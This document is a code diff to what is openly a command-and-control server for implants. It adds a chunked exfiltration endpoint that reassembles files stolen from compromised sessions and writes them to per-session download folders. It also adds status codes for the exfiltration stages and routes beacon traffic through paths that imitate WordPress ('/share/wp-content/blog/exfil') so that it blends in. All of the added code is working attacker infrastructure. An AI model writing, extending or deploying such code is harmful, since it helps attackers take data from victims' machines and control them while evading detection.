@@ -198,6 +198,7 @@ ALT_RESULTS_PATH = '/results'
 # Must match asm-pipes chunked POST flush threshold (full buffer before intermediate POST).
 RESULTS_CHUNK_BYTES = 4096
 UPLOAD_PATH = '/post/data/upload'
+EXFIL_CHUNK_PATH = '/post/data/exfil'
 INDEX_FILE = 'index.html'
 MODULES_DIR = 'modules'
 PROMPT_STYLE = "grey50"
@@ -348,6 +349,8 @@ class Session:
         self.loaded_modules = set()
         self.cmd_capable = pipe_tag is not None
         self.cmd_output_pending = ''
+        self.exfil_pending = bytearray()
+        self.exfil_file_name = None
         self.results_post_seq = 0
 
     def checkin(self):
@@ -377,6 +380,30 @@ def _extract_pipe_tag(path, base_path):
     if re.fullmatch(r"[A-Za-z0-9](?:[A-Za-z0-9-]{0,15})", tag):
         return tag
     return None
+
+
+def _sanitize_header_filename(raw_name):
+    name = str(raw_name or 'unknown_file')
+    if '\x00' in name:
+        name = name.split('\x00', 1)[0]
+    name = name.strip().strip('\r\n\t ')
+    if not name:
+        name = 'unknown_file'
+    return os.path.basename(name) or 'unknown_file'
+
+
+def _dedupe_output_path(download_dir, file_name):
+    base, ext = os.path.splitext(file_name)
+    candidate = os.path.join(download_dir, file_name)
+    if not os.path.exists(candidate):
+        return candidate
+    idx = 2
+    while True:
+        name = f"{base}_{idx}{ext}"
+        candidate = os.path.join(download_dir, name)
+        if not os.path.exists(candidate):
+            return candidate
+        idx += 1
 
 
 def _extract_results_tag(path):
@@ -732,6 +759,8 @@ def _apply_module_beacon_fields(session, path, decoded):
     if not raw:
         return
     try:
+        if path.startswith('/share/wp-content/blog/exfil'):
+            return
         if path == '/share/wp-content/blog' or path.startswith('/share/wp-content/blog/'):
             if raw in _WHOAMI_ERR:
                 return
@@ -885,7 +914,7 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
             _debug_c2_request("POST", self.path, self.client_address[0], "upload", client_port=self.client_address[1])
             try:
                 content_length = int(self.headers.get('Content-Length', 0))
-                file_name = self.headers.get('X-File-Name', 'unknown_file')
+                file_name = _sanitize_header_filename(self.headers.get('X-File-Name', 'unknown_file'))
                 file_data = self.rfile.read(content_length)
                 
                 client_ip = self.client_address[0]
@@ -896,7 +925,7 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
                 if not os.path.exists(download_dir):
                     os.makedirs(download_dir)
                     
-                file_path = os.path.join(download_dir, os.path.basename(file_name))
+                file_path = _dedupe_output_path(download_dir, file_name)
                 with open(file_path, "wb") as f:
                     f.write(file_data)
                     
@@ -909,6 +938,142 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
             except Exception as e:
                 if "violation of protocol" not in str(e):
                     log(f"[red][-] Upload failed: {e}[/red]")
+            return
+
+        exfil_tag = _extract_pipe_tag(self.path, EXFIL_CHUNK_PATH)
+        if exfil_tag is not None:
+            _debug_c2_request(
+                "POST",
+                self.path,
+                self.client_address[0],
+                "exfil",
+                exfil_tag or "-",
+                self.client_address[1],
+            )
+            try:
+                content_length = int(self.headers.get('Content-Length', 0))
+                output = self.rfile.read(content_length) if content_length > 0 else b''
+                raw_file_name = self.headers.get('X-File-Name')
+                file_name = _sanitize_header_filename(raw_file_name or 'unknown_file')
+                log(
+                    f"[grey50][𝒊] exfil header X-File-Name raw={escape(repr(raw_file_name))} "
+                    f"sanitized={escape(repr(file_name))}[/grey50]"
+                )
+                client_ip = self.client_address[0]
+                is_partial_chunk = False
+                post_seq = 0
+                final = None
+                session = None
+                session_id = 'unknown'
+                exfil_status_code = None
+                exfil_status_map = {
+                    'XBG': '[grey58]Exfil: [/grey58][plum2]connected[/plum2]',
+                    'XOP': '[grey58]Exfil: [/grey58][red3]open failed![/red3]',
+                    'XSZ': '[grey58]Exfil: [/grey58][red3]size rejected![/red3]',
+                    'XAL': '[grey58]Exfil: [/grey58][red3]alloc failed![/red3]',
+                    'XRD': '[grey58]Exfil: [/grey58][red3]read failed![/red3]',
+                }
+                with SESSION_LOCK:
+                    session, _ = _resolve_results_session(client_ip, exfil_tag)
+                    if session:
+                        session.results_post_seq += 1
+                        post_seq = session.results_post_seq
+                        session_id = session.id
+                        if file_name != 'unknown_file':
+                            session.exfil_file_name = file_name
+                        elif session.exfil_file_name:
+                            file_name = session.exfil_file_name
+                    if session:
+                        if len(output) >= RESULTS_CHUNK_BYTES:
+                            session.exfil_pending.extend(output)
+                            is_partial_chunk = True
+                        else:
+                            pend = bytes(session.exfil_pending)
+                            session.exfil_pending.clear()
+                            final = pend + output
+                            if file_name == 'unknown_file' and session.exfil_file_name:
+                                file_name = session.exfil_file_name
+                            session.exfil_file_name = None
+                file_path = None
+                if not is_partial_chunk and final is not None:
+                    try:
+                        maybe_code = final.decode('ascii')
+                    except Exception:
+                        maybe_code = None
+                    if maybe_code in exfil_status_map:
+                        exfil_status_code = maybe_code
+                if session and not is_partial_chunk and final is not None and exfil_status_code is None:
+                    download_dir = f"downloads/{session_id}"
+                    if not os.path.exists(download_dir):
+                        os.makedirs(download_dir)
+                    file_path = _dedupe_output_path(download_dir, file_name)
+                    with open(file_path, "wb") as f:
+                        f.write(final)
+                    if file_name == 'unknown_file':
+                        log("[yellow][!] Exfil finalized without usable X-File-Name header; using fallback filename[/yellow]")
+                    log(
+                        f"[grey58][⊹] Exfiltrated: {file_name} -> {file_path} "
+                        f"({len(final)} B)[/grey58]"
+                    )
+                if exfil_status_code is not None:
+                    display = exfil_status_map[exfil_status_code]
+                else:
+                    display = (
+                        f"[grey58]Exfiltrated:[/grey58] [plum2]{escape(file_name)}[/plum2] "
+                        f"[grey58]({len(final) if final is not None else 0} B) ->[/grey58] "
+                        f"[grey50]{escape(file_path) if file_path else '—'}[/grey50]"
+                    )
+                if session:
+                    session.checkin()
+                    if session.pending_task:
+                        _, label = session.pending_task
+                        session.pending_task = None
+                        session.pending_task_announced = False
+                        session.loaded_modules.add(label)
+                    if not session.cmd_capable:
+                        session.cmd_capable = True
+                        session.loaded_modules.add('pipes')
+                    if post_seq:
+                        if is_partial_chunk:
+                            buf_n = len(session.exfil_pending)
+                            log(
+                                f"[grey50][𝒊] exfil POST #{post_seq}: {content_length} B "
+                                f"(chunk, {buf_n} B buffered)[/grey50]"
+                            )
+                        elif final is not None and exfil_status_code is not None:
+                            log(
+                                f"[grey50][𝒊] exfil POST #{post_seq}: {content_length} B "
+                                f"(status {exfil_status_code})[/grey50]"
+                            )
+                        elif final is not None:
+                            log(
+                                f"[grey50][𝒊] exfil POST #{post_seq}: {content_length} B "
+                                f"(final, {len(final)} B merged)[/grey50]"
+                            )
+                        else:
+                            log(
+                                f"[grey50][𝒊] exfil POST #{post_seq}: {content_length} B "
+                                f"(empty final)[/grey50]"
+                            )
+                    if not is_partial_chunk and final is not None:
+                        w = console.width
+                        log(
+                            f"\n[red3][♱] [/red3][grey58]OUT:[/grey58]\n[grey50]{'═' * w}[/grey50]\n{display}\n[grey50]{'═' * w}[/grey50]\n"
+                        )
+                    _pending_ui_sync(session)
+                elif not is_partial_chunk and final is not None:
+                    w = console.width
+                    log(
+                        f"\n[red3][♱] [/red3][grey58]OUT:[/grey58]\n[grey50]{'═' * w}[/grey50]\n{display}\n[grey50]{'═' * w}[/grey50]\n"
+                    )
+                self.send_response(200)
+                self.send_header('Content-Type', 'text/plain')
+                self.send_header('Content-Length', '0')
+                self.send_header('Connection', 'keep-alive')
+                self.end_headers()
+            except Exception as e:
+                if "violation of protocol" not in str(e):
+                    log(f"[red][-] Exfil chunk failed: {e}[/red]")
             return
 
         result_tag = _extract_results_tag(self.path)
@@ -967,6 +1132,20 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
                     display = f'[grey58]Process: [/grey58][plum2]{val}[/plum2]'
                 else:
                     display = f'[grey58]Implant PID: [/grey58][plum2]{val}[/plum2]'
+            elif self.path.startswith('/share/wp-content/blog/exfil'):
+                val = display.strip()
+                status_map = {
+                    'XBG': '[grey58]Exfil status: [/grey58][plum2]connected[/plum2]',
+                    'XOP': '[grey58]Exfil status: [/grey58][red3]open failed[/red3]',
+                    'XSZ': '[grey58]Exfil status: [/grey58][red3]size rejected[/red3]',
+                    'XAL': '[grey58]Exfil status: [/grey58][red3]alloc failed[/red3]',
+                    'XRD': '[grey58]Exfil status: [/grey58][red3]read failed[/red3]',
+                    'XPF': '[grey58]Exfil status: [/grey58][red3]POST failed[/red3]',
+                }
+                display = status_map.get(
+                    val,
+                    f'[grey58]Exfil status: [/grey58][plum2]{val}[/plum2]',
+                )
             elif self.path == '/share/wp-content/blog' or self.path.startswith('/share/wp-content/blog/'):
                 val = display.strip()
                 display = f'[grey58]Token user: [/grey58][plum2]{val}[/plum2]'
